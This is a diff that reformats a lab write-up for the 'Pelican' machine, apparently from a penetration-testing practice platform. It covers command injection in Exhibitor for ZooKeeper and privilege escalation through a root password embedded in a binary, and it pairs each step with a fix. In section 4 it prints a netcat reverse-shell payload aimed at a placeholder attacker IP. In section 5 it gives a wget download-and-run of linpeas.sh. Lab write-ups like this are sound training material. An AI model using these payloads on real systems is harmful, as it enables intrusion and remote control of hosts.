@@ -1,17 +1,24 @@
 # Pelican
 
 ## 1. Machine Information
+
 * **Target IP:** `192.168.x.98`
 * **OS:** Linux
 * **Difficulty:** Intermediate
-- **Attack Summary:** Command injection on **Exhibitor for ZooKeeper v1.0** (`java.env script` field) via `$(<command>)` yielded a reverse shell as `charles`, and inspecting the root-owned `/usr/bin/password-store` binary with `strings` exposed the `root` password (`ClogKingpinInning731`) for privilege escalation via `su`. 
+- **Attack Summary:** 
+    Command injection on **Exhibitor for ZooKeeper v1.0** (`java.env script` field) via `$(<command>)` yielded a reverse shell as `charles`, and inspecting the root-owned `/usr/bin/password-store` binary with `strings` exposed the `root` password (`ClogKingpinInning731`) for privilege escalation via `su`. 
+
 ---
+
 ## 2. Initial Access
 
-- **Vulnerability Explanation:** Exhibitor for ZooKeeper v1.0 exposes an administrative interface where the `java.env script` field is vulnerable to OS command injection via `$(<command>)`, allowing arbitrary command execution on the host (`pelican`) as `charles`.
-- **Vulnerability Fix:** Restrict network access to the Exhibitor administrative interface, sanitize or avoid executing unsanitized user input in `java.env script`, and upgrade/patch affected components where applicable.
+- **Vulnerability Explanation:** 
+    Exhibitor for ZooKeeper v1.0 exposes an administrative interface where the `java.env script` field is vulnerable to OS command injection via `$(<command>)`, allowing arbitrary command execution on the host (`pelican`) as `charles`.
+- **Vulnerability Fix:** 
+    Restrict network access to the Exhibitor administrative interface, sanitize or avoid executing unsanitized user input in `java.env script`, and upgrade/patch affected components where applicable.
 - **Severity:** Critical
-- **Steps to reproduce the attack:** Ran a full TCP port scan with `nmap`, discovering Exhibitor redirecting to `http://192.168.x.98:8080/exhibitor/v1/ui/index.html`. Checked `searchsploit` for Exhibitor exploits, started a Netcat listener, and injected a reverse shell payload using `$(<command>)` in the `java.env script` field to gain a shell as `charles`.
+- **Steps to reproduce the attack:** 
+    Ran a full TCP port scan with `nmap`, discovering Exhibitor redirecting to `http://192.168.x.98:8080/exhibitor/v1/ui/index.html`. Checked `searchsploit` for Exhibitor exploits, started a Netcat listener, and injected a reverse shell payload using `$(<command>)` in the `java.env script` field to gain a shell as `charles`.
 
 ## 3. Service Enumeration
 
@@ -23,7 +30,7 @@
 nmap -sV -sC -A -T4 --open -p- 192.168.x.98 -oN nmap-192.168.x.98.txt
 ```
 
-```bash
+```text
 # Nmap 7.99 scan initiated Tue Oct 20 06:25:25 2026 as: /usr/lib/nmap/nmap --privileged -sV -sC -A -T4 --open -p- -oN nmap-192.168.x.98.txt 192.168.206.98
 Nmap scan report for 192.168.206.98
 Host is up (0.043s latency).
@@ -93,57 +100,62 @@ OS and Service detection performed. Please report any incorrect results at https
 # Nmap done at Tue Oct 20 06:26:05 2026 -- 1 IP address (1 host up) scanned in 40.60 seconds
 ```
 
-
 ## 4. Initial Access - Command Injection to RCE
-First, searching for Exhibitor for ZooKeeper vulnerabilities with `searchsploit` reveals:
-```bash
-searchsploit exhibitor
-```
-![Searchsploit Exhibitor results](./assets/1-searchsploit.png)
 
-The vulnerability can be exploited by injecting commands via `$(<command>)` inside the `java.env script` field.
-```bash
-$(/bin/nc -e /bin/sh <Attacker-IP> <Port> &)
-```
-Second, open a listener and execute the command injection payload:
+1. Searching for Exhibitor for ZooKeeper vulnerabilities with `searchsploit` reveals:
+    ```bash
+    searchsploit exhibitor
+    ```
+    ![Searchsploit Exhibitor results](./assets/1-searchsploit.png)
 
-```bash
-rlwrap nc -lvnp <Port>
-```
-![Exploit command injection](./assets/2-command-injection.png)
+2. The vulnerability can be exploited by injecting commands via `$(<command>)` inside the `java.env script` field.
+    ```bash
+    $(/bin/nc -e /bin/sh <Attacker-IP> <Port> &)
+    ```
 
-Successfully established a connection to the target machine:
-![Connection established to target](./assets/3-target-connection.png)
+3. Open a listener and execute the command injection payload:
+    ```bash
+    rlwrap nc -lvnp <Port>
+    ```
+    ![Exploit command injection](./assets/2-command-injection.png)
 
-Local.txt value:
-```bash
-cat /home/charles/local.txt && whoami && id && hostname && ip addr show
-```
-![local.txt](./assets/4-local.png)
+4. Successfully established a connection to the target machine:
+    ![Connection established to target](./assets/3-target-connection.png)
+
+5. Local.txt value:
+    ```bash
+    cat /home/charles/local.txt && whoami && id && hostname && ip addr show
+    ```
+    ![local.txt](./assets/4-local.png)
 
 ---
 
 ## 5. Privilege Escalation
+- **Explanation:** A root-owned process (`/usr/bin/password-store`) runs on the system and embeds clear-text credentials for the `root` account (`ClogKingpinInning731`) directly inside the binary. Because the binary is readable/inspectable in the local environment, an authenticated user (`charles`) can extract the `root` password via `strings` and escalate privileges to `root`.
+- **Vulnerability Fix:** Remove hardcoded or embedded passwords from binaries and scripts; store secrets in a properly protected secret manager or restricted credential store with strict file permissions. Enforce strong, unique credentials and rotate the compromised `root` password immediately, while auditing running root processes and restricting unnecessary `su`/authentication exposure where appropriate.
+- **Severity:** Critical
+- **Steps to reproduce the attack:** After gaining a shell as `charles`, local enumeration (such as running `linpeas.sh`) identified `/usr/bin/password-store` running as `root`. Running `strings /usr/bin/password-store` exposed `Password: root:` followed by `ClogKingpinInning731`. Switching users with `su root` and supplying that password yielded an interactive `root@pelican` shell.
 
-Download and run `linpeas.sh` on the target machine to perform local enumeration:
-```bash
-wget http://<ATTACKER_IP>:<PORT>/linpeas.sh -O linpeas.sh
-chmod +x linpeas.sh
-./linpeas.sh
-```
-Running `linpeas.sh` reveals a process running as root: `/usr/bin/password-store`
-![Root process password-store found via linpeas](./assets/5-password-store-process.png)
 
-Running `strings` on `/usr/bin/password-store` reveals the `root` password:
+1. Download and run `linpeas.sh` on the target machine to perform local enumeration:
+    ```bash
+    wget http://<ATTACKER_IP>:<PORT>/linpeas.sh -O linpeas.sh
+    chmod +x linpeas.sh
+    ./linpeas.sh
+    ```
+2. Running `linpeas.sh` reveals a process running as root: `/usr/bin/password-store`
+    ![Root process password-store found via linpeas](./assets/5-password-store-process.png)
 
-```bash
-strings /usr/bin/password-store
-```
-![Root password found via strings on password-store](./assets/6-strings-password-store.png)
+3. Running `strings` on `/usr/bin/password-store` reveals the `root` password:
 
-Switching to root and enter the password `ClogKingpinInning731`:
+    ```bash
+    strings /usr/bin/password-store
+    ```
+    ![Root password found via strings on password-store](./assets/6-strings-password-store.png)
 
-![Root shell obtained via su](./assets/7-root-shell.png)
+4. Switching to root and enter the password `ClogKingpinInning731`:
+
+    ![Root shell obtained via su](./assets/7-root-shell.png)
 
 ---
 
